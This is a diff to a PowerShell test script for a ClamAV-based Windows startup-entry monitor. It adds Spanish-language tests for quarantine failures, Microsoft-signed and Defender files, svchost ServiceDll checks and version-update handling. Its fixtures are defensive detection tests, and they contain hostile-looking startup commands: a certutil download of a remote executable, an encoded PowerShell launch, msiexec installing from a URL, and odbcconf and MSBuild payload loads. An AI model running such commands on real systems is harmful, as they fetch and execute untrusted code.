@@ -5090,12 +5090,15 @@ public static class FakeStartupActions
     public static HashSet<string> Existing = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
     public static bool TrustAll;
     public static bool QuarantineInUse;
+    public static bool QuarantineFails;
+    public static Dictionary<string, string> Signers = new Dictionary<string, string>(StringComparer.OrdinalIgnoreCase);
     public static int ScanErrors;
     public static bool RemoveThrows;
     public static void Reset()
     {
         Scanned.Clear(); Quarantined.Clear(); Removed.Clear(); Infected.Clear(); Trusted.Clear(); Existing.Clear();
-        TrustAll = false; QuarantineInUse = false; ScanErrors = 0; RemoveThrows = false;
+        TrustAll = false; QuarantineInUse = false; QuarantineFails = false; ScanErrors = 0; RemoveThrows = false;
+        Signers.Clear();
     }
     public static ClamGuard.ClamdScanResult Scan(string path)
     {
@@ -5110,7 +5113,8 @@ public static class FakeStartupActions
     public static void Quarantine(string path, string signature)
     {
         Quarantined.Add(path);
-        if (QuarantineInUse) throw new System.IO.IOException("El archivo esta siendo utilizado por otro proceso (prueba).");
+        if (QuarantineInUse) throw new System.IO.IOException("El archivo esta siendo utilizado por otro proceso (prueba).", unchecked((int)0x80070020));
+        if (QuarantineFails) throw new System.IO.IOException("Acceso denegado (prueba).");
     }
     public static bool Remove(ClamGuard.StartupEntry e)
     {
@@ -5119,6 +5123,7 @@ public static class FakeStartupActions
         return true;
     }
     public static bool Exists(string path) { return Existing.Contains(path); }
+    public static string SignerOf(string path) { string s; return Signers.TryGetValue(path, out s) ? s : null; }
 }
 "@
 $svDir = Join-Path ([IO.Path]::GetTempPath()) ('ClamGuardTest-vigilancia-' + [Guid]::NewGuid().ToString('N'))
@@ -5135,6 +5140,8 @@ try {
             $baseline)
         $m.FileExists = [Func[string,bool]]{ param($p) [FakeStartupActions]::Exists($p) }
         $m.RemoveEntry = [Func[ClamGuard.StartupEntry,bool]]{ param($e) [FakeStartupActions]::Remove($e) }
+        $m.SignerOf = [Func[string,string]]{ param($p) [FakeStartupActions]::SignerOf($p) }
+        $m.IsProtectedMicrosoft = [Func[string,bool]]{ param($p) $false }
         return $m
     }
     $eventsFile = Join-Path $env:CLAMGUARD_DATA 'startup-events.json'
@@ -5184,6 +5191,20 @@ try {
     Check 'Vigilancia: archivo en uso, la nota lo dice' ($ev.Count -eq 1 -and $ev[0].Note -eq $inUseNote) "note=$($ev[0].Note)"
     $src.Entries.Remove($busy) | Out-Null
 
+    # Cuarentena que falla por otro motivo: nota generica.
+    $fa::Reset()
+    $fa::Infected.Add('C:\Users\Public\denegado.exe') | Out-Null
+    $fa::QuarantineFails = $true
+    $denied = New-StartupEntry 'RunKey' 'HKLM64' 'Denegado' 'C:\Users\Public\denegado.exe'
+    $src.Entries.Add($denied)
+    $m.Poll()
+    $ev = $m.LastEvents
+    Check 'Vigilancia: otro fallo de cuarentena no dice en uso' ($ev.Count -eq 1 -and $ev[0].Removed -and $ev[0].Note -eq [ClamGuard.StartupMonitor]::NoteQuarantineFailed) "note=$($ev[0].Note)"
+    $src.Entries.Remove($denied) | Out-Null
+    $ioe = New-Object System.IO.IOException('x', [int]-2147024864)
+    Check 'Vigilancia: 0x80070020 es violacion de uso compartido' ([ClamGuard.StartupMonitor]::IsSharingViolation((New-Object System.InvalidOperationException('y', $ioe))))
+    Check 'Vigilancia: una IOException cualquiera no es uso compartido' (-not [ClamGuard.StartupMonitor]::IsSharingViolation((New-Object System.IO.IOException('z'))))
+
     # powershell -enc: sospechoso, sin analisis, cuarentena ni retirada.
     $fa::Reset()
     $enc = New-StartupEntry 'RunKey' 'HKLM64' 'Enc' 'powershell.exe -NoP -enc SQBFAFgA'
@@ -5215,7 +5236,7 @@ try {
     Check 'Vigilancia: rundll32 analiza y aisla la DLL y retira la entrada' ($fa::Scanned -contains 'C:\Users\Public\carga.dll' -and $fa::Quarantined -contains 'C:\Users\Public\carga.dll' -and $fa::Removed -contains 'Rundll')
     $src.Entries.Remove($rd) | Out-Null
 
-    # Carga util de Windows firmada por Microsoft: se retira la entrada, nunca se aisla el archivo.
+    # Carga util de Windows firmada por Microsoft: ni cuarentena ni retirada.
     $fa::Reset()
     $fa::TrustAll = $true
     $sysDll = Join-Path $env:WINDIR 'System32\shell32.dll'
@@ -5224,8 +5245,111 @@ try {
     $src.Entries.Add($rd2)
     $m.Poll()
     $ev = $m.LastEvents
-    Check 'Vigilancia: un archivo de Windows nunca va a cuarentena' ($ev.Count -eq 1 -and $ev[0].Verdict -eq [ClamGuard.StartupVerdict]::Threat -and $fa::Quarantined.Count -eq 0 -and $fa::Removed -contains 'Rundll2' -and $ev[0].Note -eq [ClamGuard.StartupMonitor]::NoteSystemFile) "n=$($ev.Count) q=$($fa::Quarantined.Count) note=$($ev[0].Note)"
+    Check 'Vigilancia: un archivo de Windows no se aisla ni se retira' ($ev.Count -eq 1 -and $ev[0].Verdict -eq [ClamGuard.StartupVerdict]::Threat -and $fa::Quarantined.Count -eq 0 -and $fa::Removed.Count -eq 0 -and -not $ev[0].Removed -and $ev[0].Note -eq [ClamGuard.StartupMonitor]::NoteProtected) "n=$($ev.Count) q=$($fa::Quarantined.Count) note=$($ev[0].Note)"
     $src.Entries.Remove($rd2) | Out-Null
+
+    # Windows Defender: un archivo suyo firmado por Microsoft nunca se aisla ni se retira.
+    $fa::Reset()
+    $defExe = 'C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.24090.11-0\MSASCuiL.exe'
+    $fa::Infected.Add($defExe) | Out-Null
+    $m.IsProtectedMicrosoft = [Func[string,bool]]{ param($p) $p -like '*\Windows Defender\Platform\*' }
+    $def = New-StartupEntry 'RunKey' 'HKLM64' 'SecurityHealthDef' ('"' + $defExe + '"')
+    $src.Entries.Add($def)
+    $m.Poll()
+    $ev = $m.LastEvents
+    Check 'Vigilancia: Windows Defender no se aisla ni se retira' ($ev.Count -eq 1 -and $ev[0].Verdict -eq [ClamGuard.StartupVerdict]::Threat -and $fa::Quarantined.Count -eq 0 -and $fa::Removed.Count -eq 0 -and $ev[0].Note -eq [ClamGuard.StartupMonitor]::NoteProtected) "n=$($ev.Count) note=$($ev[0].Note)"
+    $m.IsProtectedMicrosoft = [Func[string,bool]]{ param($p) $false }
+    $src.Entries.Remove($def) | Out-Null
+    $pd = [Environment]::GetFolderPath('CommonApplicationData')
+    Check 'Confianza: un archivo inexistente en la carpeta de Defender no es de Microsoft' (-not [ClamGuard.StartupTrust]::IsDefenderMicrosoft((Join-Path $pd 'Microsoft\Windows Defender\Platform\noexiste.exe')))
+
+    # Servicios de svchost: se juzga su ServiceDll.
+    $fa::Reset()
+    $svch = Join-Path $env:WINDIR 'system32\svchost.exe'
+    $fa::Trusted.Add($svch) | Out-Null
+    $msDll = Join-Path $env:WINDIR 'System32\wuaueng.dll'
+    $fa::Trusted.Add($msDll) | Out-Null
+    $fa::Infected.Add('C:\Users\Public\svc.dll') | Out-Null
+    $svcBad = New-StartupEntry 'Service' 'System' 'SvcMalo' ($svch + ' -k netsvcs')
+    $svcBad.ServiceDll = 'C:\Users\Public\svc.dll'
+    $svcOk = New-StartupEntry 'Service' 'System' 'SvcWindows' ($svch + ' -k netsvcs -p')
+    $svcOk.ServiceDll = '%SystemRoot%\System32\wuaueng.dll'
+    $src.Entries.Add($svcBad); $src.Entries.Add($svcOk)
+    $m.Poll()
+    $ev = $m.LastEvents
+    Check 'Vigilancia: svchost con ServiceDll maliciosa es Threat' ($ev.Count -eq 1 -and $ev[0].Name -eq 'SvcMalo' -and $ev[0].Verdict -eq [ClamGuard.StartupVerdict]::Threat -and $ev[0].Target -eq 'C:\Users\Public\svc.dll' -and $fa::Removed -contains 'SvcMalo' -and $ev[0].ServiceDll -eq 'C:\Users\Public\svc.dll') "n=$($ev.Count) target=$($ev[0].Target)"
+    Check 'Vigilancia: svchost con ServiceDll de Microsoft no avisa ni se analiza' (-not ($fa::Scanned -contains $msDll) -and -not ($ev | Where-Object { $_.Name -eq 'SvcWindows' }))
+    $src.Entries.Remove($svcBad) | Out-Null; $src.Entries.Remove($svcOk) | Out-Null
+
+    # Binarios de Microsoft que ejecutan otra cosa: se juzga la carga util o se avisa como sospechoso.
+    $fa::Reset()
+    $fa::TrustAll = $true
+    $msi = New-StartupEntry 'RunOnceKey' 'HKLM64' 'Msi' 'msiexec.exe /i C:\Users\Public\x.msi /qn'
+    $src.Entries.Add($msi)
+    $m.Poll()
+    $ev = $m.LastEvents
+    Check 'Vigilancia: msiexec /i analiza el .msi' ($ev.Count -eq 1 -and $ev[0].Target -eq 'C:\Users\Public\x.msi' -and $fa::Scanned -contains 'C:\Users\Public\x.msi') "n=$($ev.Count) target=$($ev[0].Target)"
+    $src.Entries.Remove($msi) | Out-Null
+    $fa::Reset()
+    $fa::Infected.Add('C:\Users\Public\x2.msi') | Out-Null
+    $msi2 = New-StartupEntry 'RunOnceKey' 'HKLM64' 'Msi2' 'msiexec /i C:\Users\Public\x2.msi'
+    $cu = New-StartupEntry 'RunKey' 'HKLM64' 'Certutil' 'certutil.exe -urlcache -f http://x/y.exe C:\y.exe'
+    $src.Entries.Add($msi2); $src.Entries.Add($cu)
+    $m.Poll()
+    $ev = $m.LastEvents
+    $evMsi = $ev | Where-Object { $_.Name -eq 'Msi2' }
+    $evCu = $ev | Where-Object { $_.Name -eq 'Certutil' }
+    Check 'Vigilancia: msiexec con un .msi infectado es Threat' ($evMsi -ne $null -and $evMsi.Verdict -eq [ClamGuard.StartupVerdict]::Threat -and $fa::Removed -contains 'Msi2')
+    Check 'Vigilancia: certutil es Suspicious y no se retira' ($evCu -ne $null -and $evCu.Verdict -eq [ClamGuard.StartupVerdict]::Suspicious -and -not ($fa::Removed -contains 'Certutil'))
+    $src.Entries.Remove($msi2) | Out-Null; $src.Entries.Remove($cu) | Out-Null
+    $r = [ClamGuard.StartupCommand]::Resolve('msiexec /i https://x/y.msi', $noFile)
+    Check 'Arranque: msiexec con URL es solo en linea' ($r.IsLauncher -and $r.InlineOnly)
+    $r = [ClamGuard.StartupCommand]::Resolve('C:\Windows\Microsoft.NET\Framework\v4.0.30319\MSBuild.exe C:\Users\Public\p.xml', $noFile)
+    Check 'Arranque: MSBuild analiza el proyecto' ($r.IsLauncher -and $r.Payload -eq 'C:\Users\Public\p.xml') "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('odbcconf.exe /a {REGSVR C:\Users\Public\o.dll}', $noFile)
+    Check 'Arranque: odbcconf REGSVR analiza la DLL' ($r.IsLauncher -and $r.Payload -eq 'C:\Users\Public\o.dll') "payload=$($r.Payload)"
+
+    # Actualizaciones: misma entrada, otra version en la ruta y el mismo editor.
+    $fa::Reset()
+    $srcU = New-Object FakeStartupSource
+    $blU = Join-Path $svDir 'baseline-updates.json'
+    $mU = New-Monitor $srcU $blU
+    $paths = @{
+        U1 = @('C:\Program Files\Google\Chrome\Application\120.0.6099.71\chrome.exe', 'C:\Program Files\Google\Chrome\Application\121.0.6167.85\chrome.exe', 'Google LLC', 'Google LLC');
+        U2 = @('C:\Apps\app-1.2.3\a.exe', 'C:\Apps\app-1.2.4\a.exe', 'Editor A', 'Otro editor');
+        U3 = @('C:\Apps\sinfirma-1.0\s.exe', 'C:\Apps\sinfirma-1.1\s.exe', 'Editor S', $null);
+        U4 = @('C:\Apps\x\b.exe', 'C:\Apps\y\b.exe', 'Editor B', 'Editor B');
+        U5 = @('C:\Apps\inf-1.0\i.exe', 'C:\Apps\inf-1.1\i.exe', 'Editor I', 'Editor I')
+    }
+    $uEntries = @{}
+    foreach ($k in @('U1', 'U2', 'U3', 'U4', 'U5')) {
+        $v = $paths[$k]
+        $fa::Existing.Add($v[0]) | Out-Null
+        $fa::Signers[$v[0]] = $v[2]
+        $uEntries[$k] = New-StartupEntry 'RunKey' 'HKLM64' $k ('"' + $v[0] + '" --arranque')
+        $srcU.Entries.Add($uEntries[$k])
+    }
+    $mU.Poll()
+    foreach ($k in @('U1', 'U2', 'U3', 'U4', 'U5')) {
+        $v = $paths[$k]
+        $fa::Existing.Remove($v[0]) | Out-Null
+        $fa::Existing.Add($v[1]) | Out-Null
+        if ($v[3] -ne $null) { $fa::Signers[$v[1]] = $v[3] }
+        $uEntries[$k].Command = '"' + $v[1] + '" --arranque'
+    }
+    $fa::Infected.Add($paths['U5'][1]) | Out-Null
+    $mU.Poll()
+    $ev = $mU.LastEvents
+    $names = @($ev | ForEach-Object { $_.Name })
+    Check 'Actualizacion: Chrome con otra version y el mismo editor no avisa' (-not ($names -contains 'U1') -and $fa::Scanned -contains $paths['U1'][1]) ($names -join ',')
+    Check 'Actualizacion: con otro editor avisa' ($names -contains 'U2')
+    Check 'Actualizacion: sin firma avisa' ($names -contains 'U3')
+    Check 'Actualizacion: un cambio de carpeta que no es de version avisa' ($names -contains 'U4')
+    $evU5 = $ev | Where-Object { $_.Name -eq 'U5' }
+    Check 'Actualizacion: una actualizacion infectada es Threat' ($evU5 -ne $null -and $evU5.Verdict -eq [ClamGuard.StartupVerdict]::Threat -and $fa::Removed -contains 'U5')
+    Check 'Actualizacion: el firmante queda en la linea base' ((Get-Content $blU -Raw) -match 'Google LLC')
+    $wv = [ClamGuard.StartupMonitor]::WithoutVersions('C:\A\app-4.5.6\120.0.6099.71\x.exe')
+    Check 'Actualizacion: quita los trozos de version de la ruta' ($wv -eq 'c:\a\app-#\#\x.exe') $wv
 
     # Motor no disponible: se reintenta en el siguiente sondeo.
     $fa::Reset()
@@ -5375,7 +5499,7 @@ try {
 
     # Textos visibles traducidos.
     foreach ($k in @($inUseNote, [ClamGuard.StartupMonitor]::NoteNotRemoved, [ClamGuard.StartupMonitor]::NoteQuarantineFailed,
-            [ClamGuard.StartupMonitor]::NoteNotScanned, [ClamGuard.StartupMonitor]::NoteMissing, [ClamGuard.StartupMonitor]::NoteAllowed, [ClamGuard.StartupMonitor]::NoteSystemFile,
+            [ClamGuard.StartupMonitor]::NoteNotScanned, [ClamGuard.StartupMonitor]::NoteMissing, [ClamGuard.StartupMonitor]::NoteAllowed, [ClamGuard.StartupMonitor]::NoteProtected,
             [ClamGuard.StartupRemover]::ErrorMicrosoft)) {
         Check ('Vigilancia: texto traducido: ' + $k) ($enDict.ContainsKey($k) -and -not [string]::IsNullOrEmpty($enDict[$k]))
     }
